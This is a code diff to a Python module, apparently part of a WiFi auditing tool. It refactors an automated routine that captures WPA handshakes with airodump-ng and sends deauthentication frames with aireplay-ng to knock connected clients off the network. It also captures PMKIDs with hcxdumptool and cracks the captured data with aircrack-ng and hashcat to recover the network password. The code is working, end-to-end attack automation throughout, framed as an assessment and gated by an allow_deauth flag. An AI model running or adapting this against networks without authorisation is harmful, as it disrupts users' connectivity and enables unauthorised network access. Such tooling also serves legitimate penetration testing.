@@ -2,14 +2,13 @@
 
 from __future__ import annotations
 
-import concurrent.futures
-from concurrent.futures import ThreadPoolExecutor
 from datetime import datetime
 import subprocess
 import time
 
 from adapters.system_tools import terminate_process
 from app.safety import sanitize_filename
+from app.services.attacks.handshake_engine import pmkid_file_contains_bssid
 from attacks.commands import (
     aircrack_check,
     aircrack_crack,
@@ -27,10 +26,83 @@ from attacks.parsers import (
 from wifi.playbook import recommend_assessment
 
 
+MAX_DEAUTH_CLIENTS = 5
+DEAUTH_TIMEOUT_SECONDS = 10
+CAPTURE_EVAL_INITIAL_SECONDS = 20.0
+CAPTURE_EVAL_MAX_SECONDS = 60.0
+PMKID_PHASE_SECONDS = 30.0
+CRACK_TIMEOUT_SECONDS = 180
+MAX_CAPTURED_OUTPUT_CHARS = 100_000
+
+
+def _spawn_process(app, command, **kwargs):
+    """Start a child; the shared runner owns stdin and session cleanup."""
+    # CommandRunner always wires an owned child's stdin to DEVNULL, and the
+    # fallback below sets it explicitly, so callers may omit it.
+    kwargs.pop("stdin", None)
+    runner = getattr(app, "command_runner", None)
+    if runner is not None:
+        return runner.popen(command, **kwargs)
+    return subprocess.Popen(command, stdin=subprocess.DEVNULL, **kwargs)
+
+
+def _bounded_run(command, *, timeout: float) -> tuple[int, str]:
+    """Run a short tool call and retain only the tail of its output."""
+    try:
+        completed = subprocess.run(command, capture_output=True, text=True, timeout=timeout)
+    except subprocess.TimeoutExpired:
+        return -1, ""
+    stdout = completed.stdout or ""
+    if len(stdout) > MAX_CAPTURED_OUTPUT_CHARS:
+        stdout = stdout[-MAX_CAPTURED_OUTPUT_CHARS:]
+    return completed.returncode, stdout
+
+
+def _run_pmkid_phase(app, pmkid_pcapng, pmkid_22000, bssid: str, channel: int) -> bool:
+    """Run hcxdumptool after airodump has stopped, then verify the target AP."""
+    proc = None
+    try:
+        proc = _spawn_process(
+            app,
+            hcxdumptool_capture(app.interface_name, pmkid_pcapng, channel),
+            stdin=subprocess.DEVNULL,
+            stdout=subprocess.DEVNULL,
+            stderr=subprocess.DEVNULL,
+        )
+        if proc is None:
+            return False
+        try:
+            proc.wait(timeout=PMKID_PHASE_SECONDS)
+        except subprocess.TimeoutExpired:
+            pass
+    except OSError as exc:
+        app.logger.error(f"PMKID phase failed for {bssid}: {exc}")
+        return False
+    finally:
+        terminate_process(proc, timeout=1)
+
+    if not pmkid_pcapng.exists() or pmkid_pcapng.stat().st_size <= 0:
+        return False
+    try:
+        subprocess.run(
+            hcxpcapngtool_convert(pmkid_22000, pmkid_pcapng),
+            stdout=subprocess.DEVNULL,
+            stderr=subprocess.DEVNULL,
+            timeout=60,
+        )
+    except (subprocess.TimeoutExpired, OSError):
+        return False
+    if not pmkid_22000.exists() or pmkid_22000.stat().st_size <= 0:
+        return False
+    verifier = getattr(app, "_verify_pmkid", None)
+    if callable(verifier):
+        return bool(verifier(pmkid_22000, bssid))
+    return pmkid_file_contains_bssid(pmkid_22000, bssid)
+
+
 def run_auto_hack_single_network(app, bssid, network, session_dir, wordlist, attack_progress=None):
     """Assess one network for the automated workflow."""
     dump_proc = None
-    pmkid_proc = None
 
     try:
         if network is None:
@@ -67,7 +139,7 @@ def run_auto_hack_single_network(app, bssid, network, session_dir, wordlist, att
                     "detail": (detail or "")[:72],
                 }
 
-        _report_attack(0, "Starting capture (airodump + hcxdumptool)")
+        _report_attack(0, "Starting capture (airodump)")
         app.logger.info(f"Starting assessment on {ssid} ({bssid})")
 
         timestamp = datetime.now().strftime("%Y%m%d_%H%M%S")
@@ -90,7 +162,8 @@ def run_auto_hack_single_network(app, bssid, network, session_dir, wordlist, att
         pmkid_pcapng = pmkid_file.with_suffix(".pcapng")
         pmkid_22000 = pmkid_file.with_suffix(".22000")
 
-        dump_proc = subprocess.Popen(
+        dump_proc = _spawn_process(
+            app,
             airodump_capture(
                 app.interface_name,
                 channel=channel,
@@ -102,22 +175,17 @@ def run_auto_hack_single_network(app, bssid, network, session_dir, wordlist, att
             stderr=subprocess.DEVNULL,
         )
 
+        if dump_proc is None:
+            app.logger.error(f"Could not start airodump-ng for {ssid} (dry run or spawn failure)")
+            result["status_message"] = "[error]Failed to start handshake capture [/]"
+            result["handshake_status"] = "[red]Failed"
+            result["pmkid_status"] = "[red]Failed"
+            return result
+
         time.sleep(1)
         if dump_proc.poll() is not None:
             app.logger.error(f"Failed to start airodump-ng for {ssid} (code {dump_proc.returncode})")
             result["status_message"] = "[error]Failed to start handshake capture [/]"
-
-        pmkid_proc = subprocess.Popen(
-            hcxdumptool_capture(app.interface_name, pmkid_pcapng, channel),
-            stdin=subprocess.DEVNULL,
-            stdout=subprocess.DEVNULL,
-            stderr=subprocess.DEVNULL,
-        )
-
-        time.sleep(1)
-        if pmkid_proc.poll() is not None:
-            app.logger.error(f"Failed to start hcxdumptool for {ssid} (code {pmkid_proc.returncode})")
-            result["pmkid_status"] = "[red]Failed to start PMKID capture[/]"
 
         with open(session_dir / "auto_hack_report.txt", "a") as f:
             f.write(f"Assessment on {ssid} ({bssid}) started at {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n")
@@ -125,30 +193,18 @@ def run_auto_hack_single_network(app, bssid, network, session_dir, wordlist, att
             f.write(f"  Security: {cipher}\n")
             f.write(f"  Clients: {len(clients)}\n")
 
-
-        if clients and allow_deauth:
-            with ThreadPoolExecutor(max_workers=min(10, len(clients))) as deauth_executor:
-                deauth_tasks = []
-                for client in clients:
-                    deauth_tasks.append(
-                        deauth_executor.submit(
-                            subprocess.run,
-                            aireplay_deauth(
-                                app.interface_name,
-                                bssid=bssid,
-                                count=5,
-                                client=client,
-                            ),
-                            stdout=subprocess.DEVNULL,
-                            stderr=subprocess.DEVNULL,
-                            timeout=10,
-                        )
+        deauth_targets = sorted(str(client) for client in clients)[:MAX_DEAUTH_CLIENTS]
+        if deauth_targets and allow_deauth:
+            for client in deauth_targets:
+                try:
+                    subprocess.run(
+                        aireplay_deauth(app.interface_name, bssid=bssid, count=5, client=client),
+                        stdout=subprocess.DEVNULL,
+                        stderr=subprocess.DEVNULL,
+                        timeout=DEAUTH_TIMEOUT_SECONDS,
                     )
-                for task in concurrent.futures.as_completed(deauth_tasks):
-                    try:
-                        task.result()
-                    except Exception as exc:
-                        app.logger.error(f"Deauth error for {ssid}: {str(exc)}")
+                except (subprocess.TimeoutExpired, OSError) as exc:
+                    app.logger.error(f"Deauth error for {ssid}: {exc}")
             _report_attack(0, "Deauth done; capture phase (typically 3-5 min)")
         elif playbook.skip_deauth:
             _report_attack(0, "Passive capture (deauth skipped by playbook)")
@@ -161,6 +217,9 @@ def run_auto_hack_single_network(app, bssid, network, session_dir, wordlist, att
         handshake_found = False
         pmkid_found = False
         password_found = False
+        next_evaluation = 0.0
+        evaluation_interval = CAPTURE_EVAL_INITIAL_SECONDS
+        next_deauth = 0.0
         app.logger.info(f"Minimum capture time for {ssid}: {min_capture_time} seconds")
 
         while True:
@@ -175,53 +234,41 @@ def run_auto_hack_single_network(app, bssid, network, session_dir, wordlist, att
             else:
                 result["status_message"] = "Assessment in progress - Finalizing"
 
-            if not handshake_found:
-                cap_files = list(network_dir.glob(f"{handshake_file.name}*.cap"))
-                if cap_files:
-                    check_result = subprocess.run(
-                        aircrack_check(cap_files[0]),
-                        capture_output=True,
-                        text=True,
-                        timeout=30,
-                    )
-                    if has_aircrack_handshake(check_result.stdout):
-                        is_valid_handshake = app._verify_handshake(cap_files[0], bssid, ssid)
-                        if is_valid_handshake:
-                            handshake_found = True
-                            result["handshake_status"] = "[green]Captured"
-                            result["handshake_file"] = str(cap_files[0])
-                            app.logger.info(f"Verified handshake captured for {ssid} after {elapsed_time:.2f} seconds")
-                        else:
-                            app.logger.warning(f"Potential handshake found but failed verification for {ssid}")
-                            result["handshake_status"] = "[yellow]Needs verification"
+            # Light tools (aircrack-ng, hcxpcapngtool) run on a widening interval
+            # instead of every loop tick, keeping the radio window predictable.
+            if current_time >= next_evaluation:
+                next_evaluation = current_time + evaluation_interval
+                evaluation_interval = min(evaluation_interval * 2, CAPTURE_EVAL_MAX_SECONDS)
 
-            if not pmkid_found and pmkid_pcapng.exists():
-                subprocess.run(
-                    hcxpcapngtool_convert(pmkid_22000, pmkid_pcapng),
-                    stdout=subprocess.DEVNULL,
-                    stderr=subprocess.DEVNULL,
-                    timeout=60,
-                )
-                if pmkid_22000.exists() and pmkid_22000.stat().st_size > 0:
-                    is_valid_pmkid = app._verify_pmkid(pmkid_22000, bssid)
-                    if is_valid_pmkid:
-                        pmkid_found = True
-                        result["pmkid_status"] = "[green]Captured"
-                        result["pmkid_file"] = str(pmkid_22000)
-                        app.logger.info(f"Verified PMKID captured for {ssid} after {elapsed_time:.2f} seconds")
-                    else:
-                        app.logger.warning(f"Potential PMKID found but failed verification for {ssid}")
-                        result["pmkid_status"] = "[yellow]Needs verification"
+                if not handshake_found:
+                    cap_files = list(network_dir.glob(f"{handshake_file.name}*.cap"))
+                    if cap_files:
+                        _, output = _bounded_run(aircrack_check(cap_files[0]), timeout=30)
+                        if has_aircrack_handshake(output):
+                            is_valid_handshake = app._verify_handshake(cap_files[0], bssid, ssid)
+                            if is_valid_handshake:
+                                handshake_found = True
+                                result["handshake_status"] = "[green]Captured"
+                                result["handshake_file"] = str(cap_files[0])
+                                app.logger.info(f"Verified handshake captured for {ssid} after {elapsed_time:.2f} seconds")
+                            else:
+                                app.logger.warning(f"Potential handshake found but failed verification for {ssid}")
+                                result["handshake_status"] = "[yellow]Needs verification"
 
-            if not handshake_found and not pmkid_found and elapsed_time % 30 < 1 and clients and allow_deauth:
-                app.logger.info(f"Sending additional deauth packets for {ssid}")
-                for client in clients:
-                    subprocess.run(
-                        aireplay_deauth(app.interface_name, bssid=bssid, count=3, client=client),
-                        stdout=subprocess.DEVNULL,
-                        stderr=subprocess.DEVNULL,
-                        timeout=10,
-                    )
+            if not handshake_found and not pmkid_found and deauth_targets and allow_deauth:
+                if current_time >= next_deauth:
+                    next_deauth = current_time + 30
+                    app.logger.info(f"Sending additional deauth packets for {ssid}")
+                    for client in deauth_targets:
+                        try:
+                            subprocess.run(
+                                aireplay_deauth(app.interface_name, bssid=bssid, count=3, client=client),
+                                stdout=subprocess.DEVNULL,
+                                stderr=subprocess.DEVNULL,
+                                timeout=DEAUTH_TIMEOUT_SECONDS,
+                            )
+                        except (subprocess.TimeoutExpired, OSError) as exc:
+                            app.logger.error(f"Deauth error for {ssid}: {exc}")
 
             if elapsed_time >= min_capture_time and (handshake_found or pmkid_found):
                 app.logger.info(f"Early exit for {ssid}: Minimum time reached and data captured")
@@ -233,6 +280,22 @@ def run_auto_hack_single_network(app, bssid, network, session_dir, wordlist, att
             _report_attack(elapsed_time, result.get("status_message", ""))
             time.sleep(5)
 
+        # Release the radio before the PMKID phase so hcxdumptool and airodump-ng
+        # are never active on the same interface at the same time.
+        terminate_process(dump_proc, timeout=2)
+        dump_proc = None
+
+        if not pmkid_found:
+            _report_attack(time.time() - capture_start_time, "PMKID phase (hcxdumptool)")
+            pmkid_found = _run_pmkid_phase(app, pmkid_pcapng, pmkid_22000, bssid, channel)
+            if pmkid_found:
+                result["pmkid_status"] = "[green]Captured"
+                result["pmkid_file"] = str(pmkid_22000)
+                app.logger.info(f"Verified PMKID captured for {ssid}")
+            elif pmkid_pcapng.exists() and pmkid_pcapng.stat().st_size > 0:
+                result["pmkid_status"] = "[yellow]Needs verification"
+                app.logger.warning(f"PMKID data captured but failed verification for {ssid}")
+
         app.logger.info(f"Capture completed for {ssid} - Handshake: {handshake_found}, PMKID: {pmkid_found}")
 
         if handshake_found and wordlist:
@@ -240,13 +303,10 @@ def run_auto_hack_single_network(app, bssid, network, session_dir, wordlist, att
             cap_files = list(network_dir.glob(f"{handshake_file.name}*.cap"))
             if cap_files:
                 app.logger.info(f"Attempting to crack handshake for {ssid}")
-                crack_result = subprocess.run(
-                    aircrack_crack(cap_files[0], wordlist),
-                    capture_output=True,
-                    text=True,
-                    timeout=600,
+                _, crack_output = _bounded_run(
+                    aircrack_crack(cap_files[0], wordlist), timeout=CRACK_TIMEOUT_SECONDS
                 )
-                password = extract_wifi_password(crack_result.stdout, include_hashcat=False)
+                password = extract_wifi_password(crack_output, include_hashcat=False)
                 if password:
                     password_found = True
                     result["password"] = password
@@ -257,13 +317,18 @@ def run_auto_hack_single_network(app, bssid, network, session_dir, wordlist, att
             _report_attack(time.time() - capture_start_time, "Cracking PMKID (hashcat)")
             if pmkid_22000.exists():
                 app.logger.info(f"Attempting to crack PMKID for {ssid}")
-                hashcat_result = subprocess.run(
-                    hashcat_crack(pmkid_22000, wordlist, mode=22000, workload=0, status=True, potfile_disable=True),
-                    capture_output=True,
-                    text=True,
-                    timeout=600,
+                _, crack_output = _bounded_run(
+                    hashcat_crack(
+                        pmkid_22000,
+                        wordlist,
+                        mode=22000,
+                        workload=0,
+                        status=True,
+                        potfile_disable=True,
+                    ),
+                    timeout=CRACK_TIMEOUT_SECONDS,
                 )
-                password = extract_hashcat_password_for_bssid(hashcat_result.stdout, bssid)
+                password = extract_hashcat_password_for_bssid(crack_output, bssid)
                 if password:
                     password_found = True
                     result["password"] = password
@@ -309,4 +374,3 @@ def run_auto_hack_single_network(app, bssid, network, session_dir, wordlist, att
             with attack_progress["lock"]:
                 attack_progress["active"].pop(bssid, None)
         terminate_process(dump_proc, timeout=1)
-        terminate_process(pmkid_proc)
